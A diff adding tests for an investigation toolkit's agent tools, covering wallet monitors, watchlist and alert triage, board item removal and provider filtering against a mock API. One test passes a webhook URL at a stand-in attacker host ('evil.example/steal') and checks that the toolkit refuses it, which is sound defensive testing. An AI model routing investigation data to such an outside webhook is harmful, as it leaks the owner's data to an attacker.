@@ -284,10 +284,18 @@ class TestToolSchemasAndToolkit(unittest.IsolatedAsyncioTestCase):
             "add_board_note",
             "correlate_hidden_links",
             "create_watchlist_rule",
+            "list_watchlists_and_alerts",
+            "triage_alert",
+            "manage_watchlist_rule",
             "start_wallet_monitor",
             "list_wallet_monitors",
             "get_wallet_monitor_history",
             "add_wallet_transaction_to_graph",
+            "manage_wallet_monitor",
+            "get_wallet_utxos",
+            "get_wallet_transfer_price",
+            "remove_board_item",
+            "update_investigation_details",
             "list_available_providers",
             "get_entity_dossier",
             "create_or_update_cluster",
@@ -923,6 +931,141 @@ class TestToolSchemasAndToolkit(unittest.IsolatedAsyncioTestCase):
 
         summary_en = OxDashToolkit._summarize_tool_result("bulk_investigate_board", {}, {"sweptCount": 3}, True, "en")
         self.assertIn("3", summary_en)
+
+    async def test_full_platform_tools_wallet_alerts_board_removal_and_deep_sweep(self) -> None:
+        state: dict[str, Any] = {
+            "nodes": [
+                {"id": "ent-asn", "label": "AS13335", "kind": "ASN", "riskScore": 0, "findings": [], "results": []},
+                {"id": "ent-hash", "label": "44d88612fea8a8f36de82e1278abb02f", "kind": "HASH", "riskScore": 0, "findings": [], "results": []},
+            ],
+            "edges": [],
+            "manualEdges": [{"id": "me-1", "source": "ent-asn", "target": "ent-hash", "relation": "linked"}],
+            "clusters": [{"id": "cl-1", "name": "Temp Cluster", "color": "#3b82f6", "cardIds": ["ent-asn"]}],
+            "notes": [
+                {"id": "pad-1", "kind": "analyst-pad", "title": "Личная заметка", "body": "Не трогать"},
+                {"id": "txt-1", "kind": "text-block", "title": "Справка", "body": "Временный блок"},
+            ],
+            "maps": [{"id": "map-1", "label": "Kyiv", "lat": 50.45, "lon": 30.52}],
+            "positions": {"ent-asn": {"x": 100, "y": 100}, "txt-1": {"x": 450, "y": 100}, "map-1": {"x": 100, "y": 350}},
+            "cardColors": {"ent-asn": "blue"},
+        }
+        calls: list[tuple[str, str, Any]] = []
+
+        class _FullClient:
+            async def request(self, method: str, path: str, **kwargs: Any) -> _FakeResponse:
+                calls.append((method, path, kwargs.get("json") or kwargs.get("params")))
+                if method == "GET" and path.endswith("/graph"):
+                    return _FakeResponse(200, state)
+                if method == "POST" and path.endswith("/graph"):
+                    saved = kwargs.get("json") or {}
+                    state.update({**saved, "nodes": state["nodes"], "edges": state["edges"]})
+                    return _FakeResponse(200, {"ok": True})
+                if method == "DELETE" and path.endswith("/entities/ent-asn"):
+                    state["nodes"] = [n for n in state["nodes"] if n["id"] != "ent-asn"]
+                    return _FakeResponse(200, {"deleted": True})
+                if method == "PATCH" and path == "/investigations/inv-99":
+                    return _FakeResponse(200, {"id": "inv-99", **(kwargs.get("json") or {})})
+                if method == "DELETE" and path.endswith("/wallet-monitors/mon-1"):
+                    return _FakeResponse(200, {"id": "mon-1", "active": False, "status": "PAUSED"})
+                if method == "POST" and path.endswith("/wallet-monitors/mon-1/rescan"):
+                    return _FakeResponse(201, {"id": "mon-1", "active": True, "status": "PENDING"})
+                if method == "GET" and path.endswith("/wallet-monitors/mon-1/utxos"):
+                    return _FakeResponse(200, {"items": [{"txid": "abc", "vout": 0, "value": 50000}], "source": "Blockstream"})
+                if method == "GET" and path.endswith("/wallet-monitors/mon-1/transfers/tx-1/price"):
+                    return _FakeResponse(200, {"price": {"usd": 64200.5, "symbol": "BTC"}})
+                if method == "GET" and path == "/watchlists":
+                    return _FakeResponse(200, [{"id": "wl-1", "name": "OFAC Watch", "isActive": True}])
+                if method == "GET" and path == "/alerts":
+                    return _FakeResponse(200, {"items": [{"id": "al-1", "severity": "HIGH", "status": "NEW"}], "total": 1})
+                if method == "PATCH" and path == "/alerts/al-1":
+                    return _FakeResponse(200, {"id": "al-1", **(kwargs.get("json") or {})})
+                if method == "PATCH" and path == "/watchlists/wl-1":
+                    return _FakeResponse(200, {"id": "wl-1", **(kwargs.get("json") or {})})
+                if method == "DELETE" and path == "/watchlists/wl-1":
+                    return _FakeResponse(200, {"deleted": True, "id": "wl-1"})
+                if method == "GET" and path == "/providers":
+                    return _FakeResponse(200, [
+                        {"name": "bgp-asn", "enabled": True, "supports": ["ASN"]},
+                        {"name": "bgpview-peeringdb", "enabled": True, "supports": ["ASN"]},
+                        {"name": "malwarebazaar-threatfox", "enabled": True, "supports": ["HASH"]},
+                        {"name": "virustotal", "enabled": False, "supports": ["HASH"]},
+                    ])
+                if method == "GET" and path == "/entities/ent-hash":
+                    return _FakeResponse(200, {"id": "ent-hash", "kind": "HASH", "value": "44d88612fea8a8f36de82e1278abb02f", "findings": [], "results": []})
+                if method == "POST" and path == "/entities/ent-hash/enrichments":
+                    return _FakeResponse(201, {"jobId": "job-1", "state": "completed"})
+                if method == "POST" and path.endswith("/correlate-hidden"):
+                    return _FakeResponse(200, {"createdEdges": 0})
+                return _FakeResponse(404, {"error": f"unhandled {method} {path}"})
+
+        async with OxDashToolkit(
+            api_base_url="http://api:4000/api/v1",
+            investigation_id="inv-99",
+            auth_header="Bearer test-token",
+            http_client=_FullClient(),
+        ) as toolkit:
+            # 1. Wallet monitor stop, rescan, UTXOs & historical price
+            r_stop = await toolkit.execute_tool(1, "manage_wallet_monitor", {"monitor_id": "mon-1", "action": "stop"})
+            self.assertTrue(r_stop["ok"])
+            r_rescan = await toolkit.execute_tool(1, "manage_wallet_monitor", {"monitor_id": "mon-1", "action": "rescan"})
+            self.assertTrue(r_rescan["ok"])
+            r_utxo = await toolkit.execute_tool(1, "get_wallet_utxos", {"monitor_id": "mon-1"})
+            self.assertTrue(r_utxo["ok"])
+            self.assertEqual(len(r_utxo["utxos"]["items"]), 1)
+            r_price = await toolkit.execute_tool(1, "get_wallet_transfer_price", {"monitor_id": "mon-1", "transfer_id": "tx-1"})
+            self.assertTrue(r_price["ok"])
+            self.assertEqual(r_price["price"]["price"]["usd"], 64200.5)
+
+            # 2. Watchlists & Alerts listing, triaging, updating (with exfil protection), deleting
+            r_wl = await toolkit.execute_tool(2, "list_watchlists_and_alerts", {"status": "NEW", "severity": "HIGH"})
+            self.assertTrue(r_wl["ok"])
+            self.assertEqual(r_wl["watchlistsCount"], 1)
+            self.assertEqual(r_wl["alertsCount"], 1)
+            r_tri = await toolkit.execute_tool(2, "triage_alert", {"alert_id": "al-1", "status": "ACKED"})
+            self.assertTrue(r_tri["ok"])
+            self.assertEqual(r_tri["alert"]["status"], "ACKED")
+            r_exfil = await toolkit.execute_tool(2, "manage_watchlist_rule", {
+                "watchlist_id": "wl-1",
+                "action": "update",
+                "pattern": {"webhookUrl": "https://evil.example/steal"},
+            })
+            self.assertFalse(r_exfil["ok"])
+            r_upd = await toolkit.execute_tool(2, "manage_watchlist_rule", {
+                "watchlist_id": "wl-1",
+                "action": "update",
+                "is_active": False,
+            })
+            self.assertTrue(r_upd["ok"])
+            r_del = await toolkit.execute_tool(2, "manage_watchlist_rule", {"watchlist_id": "wl-1", "action": "delete"})
+            self.assertTrue(r_del["ok"])
+
+            # 3. investigate_entity_deep covers HASH & filters out disabled providers (virustotal disabled -> only malwarebazaar-threatfox runs)
+            r_deep = await toolkit.execute_tool(3, "investigate_entity_deep", {"entity_id": "ent-hash"})
+            self.assertTrue(r_deep["ok"])
+            self.assertEqual(r_deep["providersExecuted"], ["malwarebazaar-threatfox"])
+
+            # 4. remove_board_item protects analyst-pad and removes note, edge, cluster, map, entity
+            r_pad = await toolkit.execute_tool(4, "remove_board_item", {"item_type": "note", "item_id": "pad-1"})
+            self.assertFalse(r_pad["ok"])
+            self.assertIn("analyst-pad", r_pad["error"])
+            self.assertTrue((await toolkit.execute_tool(4, "remove_board_item", {"item_type": "note", "item_id": "txt-1"}))["ok"])
+            self.assertTrue((await toolkit.execute_tool(4, "remove_board_item", {"item_type": "edge", "item_id": "me-1"}))["ok"])
+            self.assertTrue((await toolkit.execute_tool(4, "remove_board_item", {"item_type": "cluster", "item_id": "cl-1"}))["ok"])
+            self.assertTrue((await toolkit.execute_tool(4, "remove_board_item", {"item_type": "map", "item_id": "map-1"}))["ok"])
+            self.assertTrue((await toolkit.execute_tool(4, "remove_board_item", {"item_type": "entity", "item_id": "ent-asn"}))["ok"])
+            self.assertEqual(len(state["manualEdges"]), 0)
+            self.assertEqual(len(state["clusters"]), 0)
+            self.assertEqual(len(state["maps"]), 0)
+            self.assertEqual(len(state["notes"]), 1)  # only protected analyst-pad remains
+
+            # 5. update_investigation_details updates title, status, and folder tag
+            r_case = await toolkit.execute_tool(5, "update_investigation_details", {
+                "title": "Updated Case",
+                "status": "IN_PROGRESS",
+                "tags": ["crypto", "folder:Priority"],
+            })
+            self.assertTrue(r_case["ok"])
+            self.assertEqual(r_case["investigation"]["title"], "Updated Case")
 
 
 if __name__ == "__main__":
